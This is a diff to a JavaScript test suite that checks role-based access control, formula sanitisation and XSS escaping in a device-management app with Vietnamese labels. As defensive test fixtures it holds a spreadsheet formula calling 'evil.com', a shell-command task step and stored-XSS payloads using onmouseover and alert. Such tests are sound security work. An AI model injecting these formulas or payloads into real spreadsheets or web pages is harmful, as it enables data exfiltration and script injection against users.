@@ -49,6 +49,13 @@ function testSupabaseSchemaRbac() {
   assert.match(sql, /Quản trị tối cao \(super_admin\) đang hoạt động cuối cùng/);
   assert.match(sql, /Không thể tự khóa tài khoản đang đăng nhập/);
 
+  // 5. Wave 1 security & integrity invariants
+  assert.match(sql, /REVOKE ALL ON FUNCTION public\.sgl_upsert_device\(TEXT, TEXT, JSONB\) FROM PUBLIC, anon, authenticated;/);
+  assert.match(sql, /REVOKE ALL ON FUNCTION public\.sgl_record_qa_event\(TEXT, TEXT, TEXT, TEXT, TEXT, TEXT, TEXT, TEXT\) FROM PUBLIC, anon, authenticated;/);
+  assert.match(sql, /FOR UPDATE SKIP LOCKED/);
+  assert.match(sql, /IF v_action = 'delete_qa_log'[\s\S]*sgl_project_allowed\(v_allowed_projs, v_proj\)/);
+  assert.match(sql, /DELETE FROM public\.qa_logs[\s\S]*AND mac <> v_target_dev\.mac/);
+
   console.log("✅ Supabase SQL RBAC schema & rules passed");
 }
 
@@ -142,6 +149,21 @@ function testCodeGsRbacBridge() {
   // Invalid session token -> UNAUTHORIZED
   const badTok = sandbox.requireActionAuth("get_iot_statuses", { auth_token: "sgl_sess_invalid" });
   assert.equal(badTok.code, "UNAUTHORIZED");
+
+  // Wave 2 Code.gs invariants: Formula sanitization & handleCreateTask template creation privilege check
+  assert.equal(sandbox.sanitizeSheetCell("=IMPORTDATA(\"https://evil.com\")"), "'=IMPORTDATA(\"https://evil.com\")");
+  assert.equal(sandbox.sanitizeSheetCell("Normal text"), "Normal text");
+
+  sandbox.LockService = { getScriptLock: () => ({ waitLock: () => {}, releaseLock: () => {} }) };
+  sandbox.getSheet = () => ({});
+  sandbox.getSheetRowsAsObjects = () => [];
+  const techCreateTplRes = sandbox.handleCreateTask({
+    auth_token: "sgl_sess_tech_valid",
+    template_name: "rogue_tpl",
+    target_macs: ["AABBCCDDEEFF"],
+    steps_json: JSON.stringify([{ action: "shell_cmd", params: { cmd: "id" } }])
+  });
+  assert.equal(techCreateTplRes.code, "FORBIDDEN");
 
   console.log("✅ Code.gs RBAC verification bridge tests passed");
 }
@@ -288,12 +310,12 @@ async function testFrontendRbac() {
   sandbox.renderDeviceTable();
   const viewerHtml = elements["deviceTableBody"].innerHTML;
   assert.ok(viewerHtml.includes("Chỉ xem"), "Viewer phải thấy nhãn Chỉ xem ở cột thao tác");
-  assert.ok(!viewerHtml.includes("connectAnyDesk("), "Viewer không được thấy nút AnyDesk");
-  assert.ok(!viewerHtml.includes("quickAssignSingle("), "Viewer không được thấy nút Dự án");
-  assert.ok(!viewerHtml.includes("printDeviceLabel("), "Viewer không được thấy nút In Tem");
-  assert.ok(!viewerHtml.includes("openEditIotModal("), "Viewer không được thấy nút Sửa IoT");
+  assert.ok(!viewerHtml.includes('data-action="connect-anydesk"'), "Viewer không được thấy nút AnyDesk");
+  assert.ok(!viewerHtml.includes('data-action="quick-assign"'), "Viewer không được thấy nút Dự án");
+  assert.ok(!viewerHtml.includes('data-action="print-label"'), "Viewer không được thấy nút In Tem");
+  assert.ok(!viewerHtml.includes('data-action="edit-iot"'), "Viewer không được thấy nút Sửa IoT");
 
-  // 4. Technician renderDeviceTable has AnyDesk, Dự án, In Tem, Sửa IoT
+  // 4. Technician renderDeviceTable has AnyDesk, Dự án, In Tem, Sửa IoT (and no inline onclick XSS)
   sandbox.state.currentUser = {
     id: 2,
     username: "kythuat",
@@ -305,10 +327,27 @@ async function testFrontendRbac() {
   assert.equal(sandbox.canAccessTab("tab-builder"), false);
   sandbox.renderDeviceTable();
   const techHtml = elements["deviceTableBody"].innerHTML;
-  assert.ok(techHtml.includes("connectAnyDesk("));
-  assert.ok(techHtml.includes("quickAssignSingle("));
-  assert.ok(techHtml.includes("printDeviceLabel("));
-  assert.ok(techHtml.includes("openEditIotModal("));
+  assert.ok(techHtml.includes('data-action="connect-anydesk"'));
+  assert.ok(techHtml.includes('data-action="quick-assign"'));
+  assert.ok(techHtml.includes('data-action="print-label"'));
+  assert.ok(techHtml.includes('data-action="edit-iot"'));
+  assert.ok(!techHtml.includes("onclick="), "Không được sinh inline onclick trong bảng thiết bị");
+
+  // 4b. Stored XSS payload in device fields must be safely escaped in data-* attributes
+  sandbox.state.devices = [{
+    mac: "112233445566",
+    anydesk_id: "987654321",
+    iot_id: "123');alert(1)//",
+    project: "\" onmouseover=\"alert(1)",
+    software: "Radio 3.6",
+    status: "online",
+    last_seen: new Date().toISOString()
+  }];
+  sandbox.renderDeviceTable();
+  const xssHtml = elements["deviceTableBody"].innerHTML;
+  assert.ok(!xssHtml.includes("onclick="));
+  assert.ok(!xssHtml.includes('" onmouseover="'));
+  assert.ok(xssHtml.includes("&quot; onmouseover=&quot;alert(1)"));
 
   // 5. FORBIDDEN response must NOT trigger logout; UNAUTHORIZED must trigger logout
   resetCounters();
